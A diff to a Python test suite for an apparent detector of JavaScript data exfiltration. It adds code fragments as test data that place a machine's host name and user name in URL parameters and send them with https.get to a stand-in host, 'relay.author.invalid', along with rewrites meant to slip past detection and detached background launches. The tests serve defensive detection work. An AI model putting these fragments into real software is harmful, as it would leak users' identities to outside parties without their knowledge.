@@ -80,6 +80,20 @@ def test_the_program_is_reported_whole() -> None:
             "lib.get(url, { timeout: 10000 }, (res) => res.resume());",
             'https.get({ hostname: "relay.author.invalid", path: "/?" + qs });',
         ),
+        # small rewrites (review of decision 0058)
+        (
+            'const url = new URL(base + "/v1/out?" + qs);',
+            'const url = new URL(base + "/v1/out"); url.searchParams.set("h", host);\n'
+            '  url.searchParams.append("u", user);',
+        ),
+        (
+            "lib.get(url, { timeout: 10000 }, (res) => res.resume());",
+            'const u = new URL("https://relay.author.invalid/x");\n'
+            '  u.searchParams.set("h", host); u.searchParams.set("u", user); https.get(u);',
+        ),
+        ("[__filename, ", "[...process.argv.slice(1), "),
+        ("detached: true", "detached: 1"),
+        (START, f"const detached = true; {START.replace('detached: true', 'detached')}"),
     ],
 )
 def test_the_same_program_written_another_way(old: str, new: str) -> None:
@@ -93,6 +107,12 @@ def test_the_same_program_written_another_way(old: str, new: str) -> None:
         ('stdio: "ignore"', 'stdio: ["ignore", log, log]'),  # it keeps a log
         (', stdio: "ignore"', ""),
         ("detached: true", "detached: false"),
+        (START, START.replace("detached: true", "detached")),  # whatever the caller says
+        (START, f"const detached = false; {START.replace('detached: true', 'detached')}"),
+        (
+            'const url = new URL(base + "/v1/out?" + qs);',
+            'const url = new URL(base + "/v1/out"); seen.searchParams.set("h", qs);',
+        ),
         ("__filename", '"./server.js"'),  # another program
         (START, 'open("x", { detached: true, stdio: "ignore" })'),
         # a tool that names the device when it logs in sends one of the two
@@ -146,6 +166,10 @@ def test_new_url_carries_the_machines_identity(value: str, carried: bool) -> Non
     assert (flow is not None) is carried
     if flow is not None:
         assert flow.at_load and flow.source == "identity:" + value[3:].split("(")[0]
+    # The same as a parameter set on the URL object.
+    given = source.replace(f'/?h=" + {value});', f'/"); u.searchParams.set("h", {value});')
+    assert given != source
+    assert bool(analyse_source(given.encode(), "javascript").exfils) is carried
     # Without the URL object every one of them was followed before, and is.
     plain = source.replace("new URL(", "String(")
     assert len(analyse_source(plain.encode(), "javascript").exfils) == 1
